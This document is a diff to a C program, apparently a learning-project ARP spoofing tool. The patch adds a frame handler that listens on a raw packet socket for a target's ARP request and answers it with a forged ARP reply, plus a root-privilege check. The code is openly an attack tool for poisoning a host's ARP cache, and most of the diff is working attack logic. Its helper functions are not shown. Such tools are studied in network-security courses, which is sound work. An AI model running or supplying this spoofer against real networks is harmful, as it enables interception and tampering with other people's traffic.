@@ -1,6 +1,7 @@
 #include <arpa/inet.h>
 #include <errno.h>
 #include <linux/if_ether.h>
+#include <linux/if_packet.h>
 #include <stddef.h>
 #include <stdint.h>
 #include <stdio.h>
@@ -9,14 +10,6 @@
 #include <sys/socket.h>
 #include <unistd.h>
 #include "network.h"
-
-typedef struct s_result {
-	uint8_t		sha[6];
-	uint8_t		tha[6];
-	uint32_t	spa;
-	uint32_t	tpa;
-	int			status;
-} t_result;
 
 static t_result parser(char *av1, char *av2, char *av3, char *av4)
 {
@@ -93,11 +86,36 @@ static int decoder(t_arp_frame *frame)
 	return operation;
 }
 
-static int	arp_reader(void)
+/*
+* Returns 1 when a forged reply was sent (mission done, stop the loop),
+* 0 to keep listening and -1 on a send error.
+*/
+static int	handle_frame(int sockfd, t_arp_frame *frame, int ifindex,
+		const t_result *cfg)
 {
-	int				sockfd = 0;
-	ssize_t			data = 0;
-	t_arp_frame		frame;
+	t_arp_frame	reply;
+
+	if (decoder(frame) < 0)
+		return 0;
+	if (!arp_request_matches(frame, cfg))
+		return 0;
+
+	printf("Matched target request for our source IP; forging reply.\n");
+	build_arp_reply(&reply, cfg);
+	if (send_arp_reply(sockfd, ifindex, &reply, cfg) == -1)
+		return -1;
+	printf("Forged ARP reply sent to target.\n");
+	return 1;
+}
+
+static int	arp_reader(const t_result *cfg)
+{
+	int					sockfd;
+	int					res;
+	ssize_t				data;
+	socklen_t			slen;
+	struct sockaddr_ll	sll;
+	t_arp_frame			frame;
 
 	sockfd = socket(AF_PACKET, SOCK_RAW, htons(ETH_P_ARP));
 	if (sockfd == -1)
@@ -105,35 +123,28 @@ static int	arp_reader(void)
 		fprintf(stderr, "socket failed: %s\n", strerror(errno));
 		return -1;
 	}
-
 	while (1)
 	{
-		data = recvfrom(sockfd, &frame, sizeof(frame), 0, NULL, NULL);
+		slen = sizeof(sll);
+		data = recvfrom(sockfd, &frame, sizeof(frame), 0,
+				(struct sockaddr *)&sll, &slen);
 		if (data == -1)
 		{
 			fprintf(stderr, "recvfrom failed: %s\n", strerror(errno));
-			if (close(sockfd) == -1)
-				fprintf(stderr, "close failed: %s\n", strerror(errno));
+			close(sockfd);
 			return -1;
 		}
-		if ((size_t)data != sizeof(frame))
+		if ((size_t)data < sizeof(frame))
 		{
-			fprintf(stderr, "Incomplete frame: received %zd bytes, expected %zu\n", \
-						data, sizeof(frame));
+			fprintf(stderr, "Incomplete frame: received %zd bytes, expected %zu\n",
+					data, sizeof(frame));
 			continue;
 		}
-		else
+		res = handle_frame(sockfd, &frame, sll.sll_ifindex, cfg);
+		if (res != 0)
 		{
-			if (decoder(&frame) == 0)
-			{
-				// hexdump just for testing & debug
-				uint8_t *ptr;
-				ptr = (uint8_t*)&frame;
-				for (size_t i = 0; i < sizeof(frame); i++)
-					printf("hexdump: %02x\n", ptr[i]);
-			}
-			else
-				continue;
+			close(sockfd);
+			return (res == 1) ? 0 : -1;
 		}
 	}
 }
@@ -145,6 +156,12 @@ int main(int ac, char **av)
  		fprintf(stderr, "Usage: %s <source ip> <source mac> <target ip> <target mac>\n", av[0]);
  		return EXIT_FAILURE;
  	}
+	if (geteuid() != 0)
+	{
+		fprintf(stderr, "%s: must be run as root (CAP_NET_RAW required)\n", av[0]);
+		return EXIT_FAILURE;
+	}
+
  	char		*src_ip = av[1];
  	char		*src_mac = av[2];
  	char		*target_ip = av[3];
@@ -155,7 +172,7 @@ int main(int ac, char **av)
 	if (local_result.status == -1)
 		return EXIT_FAILURE;
 
-	if (arp_reader() == -1)
+	if (arp_reader(&local_result) == -1)
 		return EXIT_FAILURE;
 
 	return EXIT_SUCCESS;
